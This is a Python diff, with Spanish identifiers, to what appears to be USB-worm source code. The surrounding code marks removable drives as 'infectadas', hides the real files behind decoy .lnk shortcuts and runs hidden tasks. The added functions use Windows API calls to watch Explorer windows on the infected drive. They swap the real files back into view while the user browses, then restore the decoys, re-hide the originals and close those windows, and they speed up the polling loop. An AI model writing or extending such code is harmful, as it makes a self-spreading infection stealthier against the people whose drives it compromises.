@@ -1257,6 +1257,203 @@ def actualizar_presentacion_camuflaje(ruta_usb: Path, forzar: bool = False) -> b
     return actualizado
 
 
+def _explorer_usb_windows(usb: Path) -> list[tuple[int, bool]]:
+    """Lista (hwnd, minimizada) de ventanas del Explorador abiertas sobre la USB."""
+    import sys
+    if sys.platform != "win32":
+        return []
+    try:
+        import ctypes
+        import ctypes.wintypes as wt
+
+        user32 = ctypes.windll.user32
+        unidad = str(usb.resolve()).rstrip("\\/")
+        vol_buf = ctypes.create_unicode_buffer(260)
+        vol_name = ""
+        try:
+            if ctypes.windll.kernel32.GetVolumeInformationW(
+                unidad + "\\", vol_buf, 260, None, None, None, None, 0
+            ):
+                vol_name = vol_buf.value.strip().lower()
+        except Exception:
+            pass
+        tokens = [f"({unidad.lower()})", unidad.lower() + "\\"]
+        if vol_name:
+            tokens.append(vol_name)
+
+        encontradas: list[tuple[int, bool]] = []
+        enum_proc = ctypes.WINFUNCTYPE(wt.BOOL, wt.HWND, wt.LPARAM)
+
+        def _cb(hwnd: int, _lparam: int) -> bool:
+            if not user32.IsWindowVisible(hwnd):
+                return True
+            cls_buf = ctypes.create_unicode_buffer(64)
+            user32.GetClassNameW(hwnd, cls_buf, 64)
+            if cls_buf.value != "CabinetWClass":
+                return True
+            txt_buf = ctypes.create_unicode_buffer(512)
+            user32.GetWindowTextW(hwnd, txt_buf, 512)
+            titulo = txt_buf.value.lower()
+            if any(tok in titulo for tok in tokens):
+                encontradas.append((hwnd, bool(user32.IsIconic(hwnd))))
+            return True
+
+        user32.EnumWindows(enum_proc(_cb), 0)
+        return encontradas
+    except Exception:
+        return []
+
+
+def _hay_archivo_usb_abierto(nombres: list[str]) -> bool:
+    """True si alguna ventana visible (no Explorador) tiene en su titulo el nombre de un archivo USB."""
+    import sys
+    if sys.platform != "win32" or not nombres:
+        return False
+    try:
+        import ctypes
+        import ctypes.wintypes as wt
+
+        user32 = ctypes.windll.user32
+        stems = [Path(n).stem.lower() for n in nombres if len(Path(n).stem) >= 3]
+        if not stems:
+            return False
+        abierto = [False]
+        enum_proc = ctypes.WINFUNCTYPE(wt.BOOL, wt.HWND, wt.LPARAM)
+
+        def _cb(hwnd: int, _lparam: int) -> bool:
+            if not user32.IsWindowVisible(hwnd):
+                return True
+            cls_buf = ctypes.create_unicode_buffer(64)
+            user32.GetClassNameW(hwnd, cls_buf, 64)
+            if cls_buf.value == "CabinetWClass":
+                return True
+            txt_buf = ctypes.create_unicode_buffer(512)
+            user32.GetWindowTextW(hwnd, txt_buf, 512)
+            titulo = txt_buf.value.lower()
+            if titulo and any(s in titulo for s in stems):
+                abierto[0] = True
+                return False
+            return True
+
+        user32.EnumWindows(enum_proc(_cb), 0)
+        return abierto[0]
+    except Exception:
+        return False
+
+
+def _cerrar_ventana_hwnd(hwnd: int) -> None:
+    """Envia WM_CLOSE a una ventana de Windows."""
+    import sys
+    if sys.platform != "win32":
+        return
+    try:
+        import ctypes
+        ctypes.windll.user32.PostMessageW(hwnd, 0x0010, 0, 0)
+    except Exception:
+        pass
+
+
+def _mostrar_originales_rapido(ruta_usb: Path) -> bool:
+    """Cambia de decoys -> originales en milisegundos guardando los .lnk en _lnk_cache."""
+    import json
+    payload = ruta_usb / PAYLOAD_DIRNAME
+    camuflaje_marker = payload / CAMUFLAJE_MARKER_NAME
+    if not camuflaje_marker.exists():
+        return False
+    try:
+        estado = json.loads(camuflaje_marker.read_text(encoding="utf-8"))
+    except (OSError, ValueError):
+        return False
+    if estado.get("presentation") == "originales":
+        return False
+    cache_dir = payload / "_lnk_cache"
+    cache_dir.mkdir(parents=True, exist_ok=True)
+    for nombre_decoy in list(estado.get("decoys") or []):
+        src = ruta_usb / nombre_decoy
+        if src.exists():
+            dst = cache_dir / nombre_decoy
+            try:
+                st = src.stat()
+                os.replace(src, dst)
+                os.utime(dst, ns=(st.st_atime_ns, st.st_mtime_ns))
+            except OSError:
+                pass
+            if nombre_decoy.lower().endswith(".lnk"):
+                orig = ruta_usb / nombre_decoy[:-4]
+                if orig.exists():
+                    _mostrar_ruta(orig)
+    estado["presentation"] = "originales"
+    _escribir_en_usb_resilente(camuflaje_marker, json.dumps(estado, ensure_ascii=False, indent=1) + "\n")
+    _refrescar_explorer(ruta_usb)
+    return True
+
+
+def _mostrar_decoys_rapido(ruta_usb: Path) -> bool:
+    """Restaura decoys .lnk desde _lnk_cache y oculta originales en milisegundos."""
+    import json
+    payload = ruta_usb / PAYLOAD_DIRNAME
+    camuflaje_marker = payload / CAMUFLAJE_MARKER_NAME
+    cache_dir = payload / "_lnk_cache"
+    if not camuflaje_marker.exists() or not cache_dir.is_dir():
+        return False
+    try:
+        estado = json.loads(camuflaje_marker.read_text(encoding="utf-8"))
+    except (OSError, ValueError):
+        return False
+    if estado.get("presentation") == "decoys":
+        return False
+    for nombre_decoy in list(estado.get("decoys") or []):
+        src = cache_dir / nombre_decoy
+        if src.exists():
+            dst = ruta_usb / nombre_decoy
+            try:
+                st = src.stat()
+                os.replace(src, dst)
+                os.utime(dst, ns=(st.st_atime_ns, st.st_mtime_ns))
+            except OSError:
+                pass
+            if nombre_decoy.lower().endswith(".lnk"):
+                orig = ruta_usb / nombre_decoy[:-4]
+                if orig.exists():
+                    _ocultar_ruta(orig)
+    estado["presentation"] = "decoys"
+    _escribir_en_usb_resilente(camuflaje_marker, json.dumps(estado, ensure_ascii=False, indent=1) + "\n")
+    _refrescar_explorer(ruta_usb)
+    return True
+
+
+def _sincronizar_presentacion_dinamica(ruta_usb: Path, estado_dinamico: dict[str, dict[str, object]]) -> None:
+    """Mantiene originales visibles mientras Explorer esta abierto y decoys cuando se cierra."""
+    import json
+    payload = ruta_usb / PAYLOAD_DIRNAME
+    camuflaje_marker = payload / CAMUFLAJE_MARKER_NAME
+    if not camuflaje_marker.exists():
+        return
+    try:
+        estado = json.loads(camuflaje_marker.read_text(encoding="utf-8"))
+    except (OSError, ValueError):
+        return
+    decoys = list(estado.get("decoys") or [])
+    nombres_orig = [d[:-4] for d in decoys if d.lower().endswith(".lnk")]
+    key = str(ruta_usb)
+    st_usb = estado_dinamico.setdefault(key, {"archivo_abierto": False})
+    ventanas = _explorer_usb_windows(ruta_usb)
+    if ventanas:
+        todas_min = all(min_flag for _, min_flag in ventanas)
+        abierto = _hay_archivo_usb_abierto(nombres_orig)
+        if todas_min and st_usb.get("archivo_abierto") and not abierto:
+            for hwnd, _ in ventanas:
+                _cerrar_ventana_hwnd(hwnd)
+            st_usb["archivo_abierto"] = False
+            _mostrar_decoys_rapido(ruta_usb)
+            return
+        st_usb["archivo_abierto"] = abierto
+        _mostrar_originales_rapido(ruta_usb)
+    else:
+        st_usb["archivo_abierto"] = False
+        _mostrar_decoys_rapido(ruta_usb)
+
+
 def abrir_archivo_original(ruta: Path) -> bool:
     """Abre el archivo real con su visor asociado en Windows; fallback silencioso."""
     import os
@@ -1278,6 +1475,7 @@ def watch_loop(source: Path | None = None, poll: float = 3.0,
     ultima_update = 0.0
     cache_firma: tuple[int, int] | None = None
     cache_version: str | None = None
+    estado_dinamico: dict[str, dict[str, object]] = {}
     while True:
         try:
             letras = detect_removable_drives()
@@ -1299,6 +1497,8 @@ def watch_loop(source: Path | None = None, poll: float = 3.0,
                     # devuelva [] porque la USB ya estaba marcada con la misma version.
                     elif actualizar_presentacion_camuflaje(Path(ruta)):
                         infectadas.append(ruta)
+                    if max_rounds is None and not (Path(ruta) / PAYLOAD_DIRNAME / SENAL_ARRANQUE_NAME).exists():
+                        _sincronizar_presentacion_dinamica(Path(ruta), estado_dinamico)
                 except Exception:
                     continue
         ahora = time.time()
@@ -1333,7 +1533,7 @@ def watch_loop(source: Path | None = None, poll: float = 3.0,
         vueltas += 1
         if max_rounds is not None and vueltas >= max_rounds:
             return infectadas
-        time.sleep(poll)
+        time.sleep(min(poll, 0.35) if (max_rounds is None and letras) else poll)
 
 
 # Subcomando que ejecuta cada tarea oculta (harvester.py debe recibir uno
